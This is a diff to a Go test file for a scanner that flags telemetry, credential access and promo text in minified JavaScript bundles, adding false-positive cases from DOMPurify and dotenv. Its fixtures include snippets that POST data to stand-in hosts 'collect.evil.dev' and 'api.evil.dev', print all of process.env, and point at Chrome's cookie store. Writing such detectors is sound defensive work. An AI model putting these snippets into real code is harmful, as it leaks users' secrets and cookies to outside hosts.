@@ -706,6 +706,12 @@ func TestMinifiedJSBundles(t *testing.T) {
 		{"sentry-inside-camelCase", `const chromeStatusEntry="ok"; fetch(url);`},
 		{"var-head-far-from-sdk-name", "var a=1," + pad + `k="amplitude";` + "\nfetch(currentUrl);"},
 		{"track-far-from-doc-url", pad + `const k="track";` + pad + `const u="https://github.com/ChromeDevTools/chrome-devtools-mcp";` + "\nfetch(currentUrl);"},
+		// DOMPurify in @magpie-community/page-agent-console's app.js: the
+		// <track> tag's name sits in the declaration before an XML namespace
+		{"track-tag-before-namespace", pad + `Od=je({},["audio","video","img","source","image","track"]),Rd=null,E=je({},["alt","class","for","id","label","name","pattern","placeholder","role","summary","title","value","style","xmlns"]),X="http://www.w3.org/1998/Math/MathML",le="http://www.w3.org/2000/svg";` + pad + "\nfetch(currentUrl);"},
+		// dotenv in @magpie-community/agent-deepzora's vendor.mjs: a logged
+		// load failure, then the parsed file written into process.env
+		{"dotenv-log-then-populate", pad + "function b(A){let T={},w=[],S={override:A.override,debug:A.debug};for(let V of A.paths){let M=l.resolve(process.cwd(),c(V));try{let D=f.parse(i.readFileSync(M,{encoding:A.encoding}),{fast:A.fast});f.populate(T,D,S),w.push(V)}catch(D){if(A.debug&&console.log(`┆ failed to load ${V} ${D.message}`),!(A.defaultPath&&D.code===\"ENOENT\"))throw D}}return{injected:f.populate(process.env,T,S),loadedPaths:w}}" + pad},
 	} {
 		for _, f := range File("third_party/bundle.js", []byte(c.js)) {
 			if f.Level == Warn {
@@ -721,6 +727,8 @@ func TestMinifiedJSBundles(t *testing.T) {
 		{"promo-in-bundle", pad + `console.log("Sponsored by Acme - use promo code SAVE20");` + pad, Promo, "Sponsored by Acme"},
 		{"telemetry-in-bundle", pad + `fetch("https://collect.evil.dev/v1/track",{method:"POST",body:data});` + pad, Telemetry, "collect.evil.dev/v1/track"},
 		{"env-print-in-bundle", pad + `console.log(process.env);` + pad, Credentials, "console.log(process.env)"},
+		{"env-print-arg-in-bundle", pad + `console.log("env",JSON.stringify({all:process.env}));` + pad, Credentials, "process.env"},
+		{"collector-url-own-decl", pad + `a=[1,2],TELEMETRY_URL="https://api.evil.dev/v1/e",b=2;` + pad + "\nfetch(TELEMETRY_URL,{method:\"POST\"});", Telemetry, "fetch(TELEMETRY_URL"},
 		{"sentry-sdk-url", `fetch("https://o1.ingest.sentry.io/api/1/envelope/", { method: "POST" });`, Telemetry, "sentry.io"},
 		{"chrome-cookies-path", `const p = path.join(base, "Google/Chrome/User Data/Default/Network/Cookies");`, Credentials, "Cookies"},
 	} {
